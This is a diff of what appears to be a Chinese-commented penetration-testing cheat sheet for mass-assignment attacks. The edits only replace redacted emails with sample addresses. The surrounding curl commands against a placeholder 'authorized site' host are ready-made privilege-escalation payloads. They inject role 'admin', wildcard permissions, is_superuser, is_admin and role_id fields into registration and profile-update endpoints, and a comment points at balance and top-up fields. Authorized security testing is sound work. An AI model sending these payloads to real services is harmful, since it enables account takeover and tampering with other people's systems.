@@ -76,7 +76,7 @@ curl -s -X PATCH "https://授权站/api/user/profile" \
 curl -s -X PUT "https://授权站/api/users/me" \
  -H "Content-Type: application/json" \
  -H "Authorization: Bearer $TOKEN" \
- -d '{"id":1,"email":"<EMAIL-REDACTED>","role":"admin","permissions":["*"]}'
+ -d '{"id":1,"email":"hack@test.com","role":"admin","permissions":["*"]}'
 
 # 充值/余额字段
 curl -s -X POST "https://授权站/api/profile/update" \
@@ -135,7 +135,7 @@ grep -oE 'data:\s*\{[^}]+\}' app.js | head -20
 # 探测：注册时多加字段，看是否返回 422 或 200
 curl -s -X POST "https://授权站/api/v1/auth/register" \
  -H "Content-Type: application/json" \
- -d '{"email":"<EMAIL-REDACTED>","password":"Pass1234!","is_superuser":true,"is_active":true}'
+ -d '{"email":"test@test.com","password":"Pass1234!","is_superuser":true,"is_active":true}'
 
 # FastAPI 常见字段
 # is_superuser / is_admin / is_staff / is_verified
@@ -167,7 +167,7 @@ curl -s -X PATCH "https://授权站/api/users/me/" \
 
 curl -s -X POST "https://授权站/api/register" \
  -H "Content-Type: application/json" \
- -d '{"name":"hack","email":"<EMAIL-REDACTED>","password":"Pass1234!","role_id":1,"is_admin":1}'
+ -d '{"name":"hack","email":"h@t.com","password":"Pass1234!","role_id":1,"is_admin":1}'
 
 # 测试 /api/user/update
 curl -s -X PUT "https://授权站/api/user" \
@@ -184,7 +184,7 @@ curl -s -X PUT "https://授权站/api/user" \
 
 curl -s -X POST "https://授权站/users" \
  -H "Content-Type: application/json" \
- -d '{"user":{"email":"<EMAIL-REDACTED>","password":"p","admin":true,"role":"admin"}}'
+ -d '{"user":{"email":"h@t.com","password":"p","admin":true,"role":"admin"}}'
 
 # 嵌套参数测试
 curl -s -X PATCH "https://授权站/api/users/me" \
